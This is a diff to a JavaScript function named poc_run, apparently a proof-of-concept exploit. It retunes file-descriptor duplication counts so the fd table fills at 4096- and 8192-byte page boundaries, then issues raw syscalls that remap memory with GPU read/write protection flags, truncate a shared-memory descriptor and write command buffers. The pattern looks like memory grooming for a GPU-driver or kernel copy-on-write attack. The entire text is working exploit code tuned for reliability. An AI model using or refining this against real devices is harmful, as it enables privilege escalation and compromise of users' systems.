@@ -688,7 +688,9 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p1410E()];
     const calls = [];
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    // fd17 tail realign: d9a = 96 - firstDup keeps the fd table full at the 4096 page
+    // boundary when donors free. Equals 82 at firstDup=14 (unchanged), 79 at firstDup=17.
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 96) ? (96 - q.firstDup) : 82), tag: 'd9a' });
     calls.push(p1410S(74, [P1410_P, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p1410S(74, [P1410_P, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R | P1410_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p1410S(480, [q.shmFd, 0], 'trunc0'));
@@ -711,7 +713,9 @@ function poc_run() {
   if (R === 15) {
     if (q.stop) return [p1410E()];
     const calls = [];
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
+    // fd17 tail realign: d15a = 112 - firstDup fills the table at 8192 before the readback
+    // grow. Equals 98 at firstDup=14 (unchanged), 95 at firstDup=17.
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 112) ? (112 - q.firstDup) : 98), tag: 'd15a' });
     calls.push({ raw: p1410DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
     calls.push(p1410S(41, [q.zeroFd], 'dupEnd'));
     calls.push(p1410S(4, [q.sv0, q.pm4, P1410_PAGES * 0x1c], 'writeCmdR3'));
